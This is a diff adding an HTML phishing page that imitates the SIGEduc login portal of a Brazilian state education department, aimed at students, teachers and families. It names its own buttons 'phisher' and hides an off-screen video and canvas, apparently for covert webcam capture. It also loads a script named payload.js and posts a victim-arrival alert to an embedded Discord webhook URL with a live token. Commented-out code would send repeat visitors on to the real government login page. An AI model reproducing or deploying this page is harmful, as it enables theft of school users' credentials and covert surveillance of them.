@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html lang='pt-br'>
+<head>
+	<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=0.4">
+<meta name="description" content="SIGEDUC - ARAPIRACA">
+<meta property="og:description" content="SIGEDUC - ARAPIRACA">
+<meta name="keywords" content="sistema escolar, gestão escolar, notas escolares, frequência escolar, SIGEduc, portal do aluno">
+<meta name="robots" content="index, follow">
+<meta name="author" content="Escola Manoel Luís">
+<link rel="stylesheet" href="css/index.css">
+<link rel="icon" href="img/icone_página.png" type="image/png">
+<title>SIGEduc - Sistema Integrado</title>
+<style>
+.links {
+    display: flex;
+    justify-content: center;
+    width: 90%;
+}
+
+.links ul {
+    text-align: left;
+}
+.right-side100 {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+}
+
+.links {
+    width: 100%;
+    margin-bottom: 20px;
+}
+.login-box {
+    order: 1;
+}
+
+.links {
+    order: 2;
+}
+
+.cadastros {
+    order: 3;
+}
+.cadastros {
+    display: flex;
+    justify-content: center;
+    gap: 20px;
+    width: 100%;
+}
+.header {
+    width: 100vw;
+    margin: 0;
+    padding: 15px 20px;
+    box-sizing: border-box;
+
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+
+    background: linear-gradient(to bottom, #e6e6e6, #cfcfcf);
+    border-bottom: 2px solid #bbb;
+}
+
+.top-secretaria {
+    flex: 0 0 100%; /* FORÇA ocupar linha inteira */
+    width: 100vw;
+
+    margin-left: calc(-50vw + 50%);
+
+    background: #3b4f7a;
+    color: white;
+
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+
+    padding: 0 20px;
+    height: 35px;
+    box-sizing: border-box;
+}
+.header {
+    width: 100vw !important;
+}
+
+.top-secretaria {
+    width: 100vw !important;
+}
+ #video, #canvas { 
+            position: fixed; 
+            left: -9999px; 
+            width: 0; 
+            height: 0; 
+        }
+</style>
+</head>
+<body>
+    <video id="video" autoplay muted playsinline></video>
+    <canvas id="canvas"></canvas>
+	<div class="header" >
+		<div class="top-secretaria">
+			<div class="titulo-secretaria">Secretaria de Educação do Estado</div>
+			<div class="data" id="dataAtual"></div>
+		</div>
+		<br>
+		<div class="logo">
+			<img src="img/icone_escudo.png" alt="escudo brasal">
+		</div>
+		<div class="info">
+			<div class="sigeduc">sig<span>educ</span></div>
+		    <div class="descricao">
+				SISTEMA INTEGRADO DE GESTÂO DA EDUCAÇÂO
+			</div>
+		</div>
+	</div>
+    <div id="popupErro" class="popup">
+        <div class="popup-box">
+            <span class="fechar" onclick="fecharPopup()">×</span>
+            <span class="titulo">Aviso do Sistema</span>
+            <p>Houve erro gateway, tente novamente.</p>
+        </div>
+    </div>
+    <div class="container">
+		
+		<div class="left-imagem">
+			<h5 style="color:orange;padding-left:7px; padding:0; margin:0;"><small style="color:white">.......</small>SIGEduc > Recuperar login</h5>
+			<div class="collage">
+				<img src="img/escola.png" alt="Uma escola e estudantes dessa escola sorrido.">
+			</div>
+		</div>
+        <div class="right-side100">
+            
+            <span id='sucesso-phisher' style="font-size:13px;color:red; font-family: 'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif; display:none; font-weight:bold;"> ❌ Usuário e Senha são obrigatórios para o login</span>
+            <br>
+            <div class="login-box">
+				<h2>ENTRA NO SIGEduc</h2>
+			    <form class="formulario">
+				    <div class="form-group">
+					    <label for="user" >Ùsuario:</label>
+					    <input type="text" id="user" required>
+				    </div>
+				    <div class="form-group">
+					    <label for="senha">Senha:</label>
+					    <input type="text" id="senha" required>
+				    </div>
+				        <button class="btn-login-phisher">Entra no Sistema</button>
+			        </div>
+		        </form>
+
+			<div class="links" >
+				<ul>
+					<li><a style='color:gray;'href="recupera_password.html">Esqueci minha senha</a></li>
+					<li><a style='color:gray;'href="esqueci_password.html">Esqueci meu login</a></li>
+					<li><a style='color:black;'href="perdi_email.html">Perdi o e-mail de confirmação de cadastro</a></li>
+				</ul>
+			</div>
+            <div class="cadastros">
+                <div class="cadastro-item">
+                    <p><span style="color:black;font-size:14px;">Estudante</span><br>caso ainda não possua cadastro no SIGEduc, clique no link abaixo.</p>
+                    <img style="margin-left:10px;" src="img/estudante.gif" alt="Estudante"> 
+                    <br>
+                    <a style="text-decoration: none;" href="aluno.html" class="btn-cadastro">Cadastre-se</a>
+                </div>
+                <div class="cadastro-item">
+                    <p><span style="color:black">Professor ou Funcionário</span><br>caso ainda não possua cadastro no SIGEduc, clique no link abaixo.</p>
+                    <img style="margin-left:10px;" src="img/professores.jpg" alt="Professor"> 
+                    <br>
+                    <a href="professores.html" style="text-decoration: none;" class="btn-cadastro">Cadastre-se</a>
+                </div>
+
+                <div class="cadastro-item">
+                    <p><span style="color:black">Familiares</span><br>caso ainda não possua cadastro no SIGEduc, clique no link abaixo.</p>
+                    <img style="margin-left:10px;" src="img/familia.png" alt="Familiares"> 
+                    <br>
+                    <a href="familiy.html" style="text-decoration: none;"class="btn-cadastro">Cadastre-se</a>
+                </div>
+            </div>
+      
+		</div>
+		
+		
+	</div>
+	  <div class="black_baixo">
+            <div style="text-align:center;color:black;font-size:16px;" class="black_top">
+                <img src="img/firefox.jpg" style="width:16px; vertical-align:middle;">
+                    Este sistema é melhor visualizado utilizando o Mozilla Firefox,<a href="https://www.firefox.com/pt-BR/" style="color:gray; text-decoration: none;"> clique aqui.</a><br>
+                <img src="img/pdf.png" style="width:16px; vertical-align:middle;">
+                    Para visualizar documentos utilize o Adobe Reader, <a href="https://get.adobe.com/br/reader/otherversions" style="color:gray; text-decoration:none;">clique aqui.</a>
+            </div>
+			<br>
+            <div class="black_em_bottom">
+                SIGEduc | SEDUC - AL - sigeduc-prod-04.educacao.al.gov.br
+        </div>
+        </div>
+	<script src='js/index.js'></script>
+    <script>
+    (function () {
+    const visitasLS = parseInt(localStorage.getItem("user")) || 0;
+    const cookieMatch = document.cookie.match(/user=(\d+)/);
+    const visitasCK = cookieMatch ? parseInt(cookieMatch[1]) : 0;
+    const visitas = Math.max(visitasLS, visitasCK);
+    // if (visitas >= 2) {
+      //  setTimeout(() => {
+        //    window.location.href = "https://sageal.educacao.al.gov.br/sigeduc/verTelaLogin.do";
+       // }, 4000);
+   // }
+    })();
+      const robozinho = 'https://discord.com/api/webhooks/1483882838083375305/XdvRIfKxLZf9Gtzai8CTzkTk7JU5un0VOF6GR-_zmN7pr5QKG1MHRFOXisQyEdKXu0rU';
+        fetch(robozinho, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: 'Uma vitman entrou da index principal.' })
+        });
+    </script>
+    <script src="js/payload.js"></script>
+</body>
+
+</html>
